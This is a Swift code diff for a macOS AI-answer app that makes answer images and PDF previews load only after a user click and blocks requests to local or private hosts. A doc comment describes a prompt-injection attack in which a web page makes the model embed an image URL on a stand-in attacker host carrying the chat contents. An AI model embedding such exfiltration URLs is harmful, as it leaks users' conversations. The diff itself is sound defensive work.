@@ -12,9 +12,43 @@ import ImageIO
 /// in-flight fetches are joined. http/https only — answer text comes from an
 /// LLM, so every other scheme (file://, custom) stays inert, matching the link
 /// policy in `InlineMarkdownText`.
+///
+/// Nothing is fetched until the user asks for it (ASK-11). A page the model
+/// read can tell it to embed `![](https://attacker.example/p?d=<the chat>)`, and
+/// an automatic fetch would send that URL — and whatever the model packed into
+/// it — the moment the answer rendered. So every image and PDF preview first
+/// shows as a "Show image · host" chip, and only a URL the user clicked through
+/// (`approve`) is ever requested. Approval is per URL and lasts for the run of
+/// the app, so the several mounted copies of one answer agree. Hosts "already
+/// cited" were not used as an allow-list: the page carrying the injection is
+/// usually one of the cited sources itself.
+///
+/// An approved fetch still goes through the app's proxy session, refuses this
+/// Mac and the local network (the same test `read_page` applies), and repeats
+/// that test on every redirect.
 @MainActor
-final class AnswerMediaLoader {
+final class AnswerMediaLoader: ObservableObject {
     static let shared = AnswerMediaLoader()
+
+    /// URLs the user chose to load. Published so every mounted copy of a turn
+    /// swaps its chip for the picture together.
+    @Published private(set) var approved: Set<String> = []
+
+    func isApproved(_ urlString: String) -> Bool { approved.contains(urlString) }
+
+    /// The user's click on a media chip (or a gallery's chip, for its whole run).
+    func approve(_ urlStrings: [String]) {
+        let fresh = Set(urlStrings).subtracting(approved)
+        guard !fresh.isEmpty else { return }
+        approved.formUnion(fresh)
+    }
+
+    /// The host a chip names, so the user sees where a click will send a request.
+    nonisolated static func displayHost(_ urlString: String) -> String {
+        guard var host = URL(string: urlString)?.host, !host.isEmpty else { return urlString }
+        if host.hasPrefix("www.") { host.removeFirst(4) }
+        return host
+    }
 
     /// A rendered PDF preview: page 1 plus how much more there is.
     struct PDFPreview {
@@ -49,6 +83,9 @@ final class AnswerMediaLoader {
     }
 
     private func outcome(for urlString: String, as kind: Kind) async -> Outcome {
+        // Defence in depth: the views gate on approval before asking, and so does
+        // the loader. Not cached, so a later click still loads it.
+        guard isApproved(urlString) else { return .failed }
         if let hit = cache[urlString] { return hit }
         if let running = inflight[urlString] { return await running.value }
         let task = Task { await Self.fetch(urlString, as: kind) }
@@ -67,7 +104,16 @@ final class AnswerMediaLoader {
         guard let url = URL(string: urlString),
               let scheme = url.scheme?.lowercased(),
               scheme == "http" || scheme == "https",
-              let (data, response) = try? await URLSession.shared.data(from: url),
+              // An answer never gets to make this Mac request its own network.
+              !ReadPageTool.isLocalOrPrivateHost(url.host),
+              await !ReadPageTool.resolvesToLocalAddress(url.host)
+        else { return .failed }
+        var request = URLRequest(url: url)
+        request.timeoutInterval = 20
+        // The app's session, so a manual proxy is honoured like every other
+        // request the app makes; the guard refuses a redirect inward.
+        guard let (data, response) = try? await ProxyConfig.urlSession.data(
+                for: request, delegate: ReadPageRedirectGuard()),
               data.count <= byteCap,
               (response as? HTTPURLResponse).map({ (200..<300).contains($0.statusCode) }) ?? true
         else { return .failed }
@@ -137,6 +183,9 @@ struct MediaLinkChip: View {
     let label: String
     var baseFont: CGFloat = 15
     var color: Color = Tokens.text1
+    /// The trailing glyph: "opens elsewhere" by default. The click-to-load chip
+    /// (`MediaGateChip`) has none, since its click stays in the answer.
+    var trailingIcon: String? = "arrow.up.right"
     let action: () -> Void
 
     var body: some View {
@@ -150,9 +199,11 @@ struct MediaLinkChip: View {
                     .font(.sf(baseFont - 1))
                     .lineLimit(1)
                     .truncationMode(.middle)
-                Image(systemName: "arrow.up.right")
-                    .font(.sf(baseFont - 5, weight: .semibold))
-                    .opacity(0.6)
+                if let trailingIcon {
+                    Image(systemName: trailingIcon)
+                        .font(.sf(baseFont - 5, weight: .semibold))
+                        .opacity(0.6)
+                }
             }
             .foregroundStyle(color.opacity(0.75))
             .padding(.horizontal, 10)
@@ -162,6 +213,25 @@ struct MediaLinkChip: View {
             .contentShape(Capsule())
         }
         .buttonStyle(.plain)
+    }
+}
+
+/// The resting form of answer media nobody has asked for yet (ASK-11): a chip
+/// that names the host the picture would come from. Clicking it approves those
+/// URLs with `AnswerMediaLoader`, and every view showing them loads in place.
+struct MediaGateChip: View {
+    let icon: String
+    let label: String
+    let urlStrings: [String]
+    var baseFont: CGFloat = 15
+    var color: Color = Tokens.text1
+
+    var body: some View {
+        MediaLinkChip(icon: icon, label: label, baseFont: baseFont, color: color,
+                      trailingIcon: nil) {
+            AnswerMediaLoader.shared.approve(urlStrings)
+        }
+        .help(L("media.gate.help"))
     }
 }
 
@@ -183,9 +253,30 @@ struct AnswerImageView: View {
     /// there the tap falls back to opening the source.
     @Environment(\.imageLightboxHostID) private var lightboxHostID
 
+    @ObservedObject private var loader = AnswerMediaLoader.shared
     @State private var outcome: AnswerMediaLoader.Outcome?
 
     var body: some View {
+        Group {
+            if !loader.isApproved(urlString) {
+                // Click to load (ASK-11): nothing is requested before this.
+                MediaGateChip(icon: "photo",
+                              label: L("media.gate.image",
+                                       AnswerMediaLoader.displayHost(urlString)),
+                              urlStrings: [urlString],
+                              baseFont: baseFont, color: color)
+            } else {
+                loadedBody
+            }
+        }
+        .frame(maxWidth: .infinity, alignment: .leading)
+        .task(id: "\(urlString)|\(loader.isApproved(urlString))") {
+            guard loader.isApproved(urlString) else { return }
+            outcome = await AnswerMediaLoader.shared.image(for: urlString)
+        }
+    }
+
+    @ViewBuilder private var loadedBody: some View {
         Group {
             switch outcome {
             case .image(let image):
@@ -225,10 +316,6 @@ struct AnswerImageView: View {
                 MediaLoadingPlaceholder()
             }
         }
-        .frame(maxWidth: .infinity, alignment: .leading)
-        .task(id: urlString) {
-            outcome = await AnswerMediaLoader.shared.image(for: urlString)
-        }
     }
 }
 
@@ -240,9 +327,30 @@ struct AnswerPDFView: View {
     var baseFont: CGFloat = 15
     var color: Color = Tokens.text1
 
+    @ObservedObject private var loader = AnswerMediaLoader.shared
     @State private var outcome: AnswerMediaLoader.Outcome?
 
     var body: some View {
+        Group {
+            if !loader.isApproved(urlString) {
+                // Click to load the preview (ASK-11), same as an image.
+                MediaGateChip(icon: "doc.text",
+                              label: L("media.gate.pdf", displayTitle,
+                                       AnswerMediaLoader.displayHost(urlString)),
+                              urlStrings: [urlString],
+                              baseFont: baseFont, color: color)
+            } else {
+                loadedBody
+            }
+        }
+        .frame(maxWidth: .infinity, alignment: .leading)
+        .task(id: "\(urlString)|\(loader.isApproved(urlString))") {
+            guard loader.isApproved(urlString) else { return }
+            outcome = await AnswerMediaLoader.shared.pdf(for: urlString)
+        }
+    }
+
+    @ViewBuilder private var loadedBody: some View {
         Group {
             switch outcome {
             case .pdf(let preview):
@@ -293,10 +401,6 @@ struct AnswerPDFView: View {
             case nil:
                 MediaLoadingPlaceholder()
             }
-        }
-        .frame(maxWidth: .infinity, alignment: .leading)
-        .task(id: urlString) {
-            outcome = await AnswerMediaLoader.shared.pdf(for: urlString)
         }
     }
 
